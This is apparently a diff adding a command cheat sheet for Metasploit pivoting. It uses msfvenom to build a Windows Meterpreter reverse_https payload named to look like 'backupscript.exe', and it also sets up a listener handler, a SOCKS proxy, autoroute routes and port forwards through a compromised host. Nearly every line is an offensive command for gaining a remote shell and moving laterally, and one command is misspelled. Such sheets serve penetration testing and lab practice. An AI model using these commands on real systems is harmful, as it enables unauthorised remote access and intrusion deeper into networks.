@@ -1,0 +1,28 @@
+% metasploit, msfconsole, msfvenom
+
+# Creating a Windows Payload with msfvenom for pivoting
+msfvenom -p windows/x64/meterpreter/reverse_https lhost= <InternalIPofPivotHost> -f exe -o backupscript.exe LPORT=8080
+
+# Configuring & Starting multi/handler (reverse_https) + background job
+msfconsole -q -x "use exploit/multi/handler; set payload windows/x64/meterpreter/reverse_https; set lhost <lhost>; set lport <lport>; exploit -j"
+
+# Configuring MSF's SOCKS proxy (version 4a)
+msfconsol -q -x "use auxiliary/server/socks_proxy; set SRVPORT <srvport>; set srvhost <srvhost>; set version 4a; run -j"
+
+# Adding routes with autoroute
+msfconsole -q -x "use post/multi/manage/autoroute; set SESSION <session_nb>; set SUBNET <subnet_no_slash>; run"
+
+# Adding routes with autoroute from meterpreter
+run autoroute -s <subnet_slash_to_be_added>
+
+# List routes with autoroute from meterpreter
+run autoroute -p
+
+# Port forward from meterpreter
+portfwd add -l <lport> -p <rport> -r <remote_ip>
+
+# Reverse port forward from meterpreter
+portfwd add -R -l <lport> -p <rport> -r <remote_ip>
+
+$ lhost: ip -4 -o addr show tun0 2>/dev/null | awk '{print $4}' | cut -d/ -f1
+$ lport: printf '8080\n8000\n443\n4444\n'
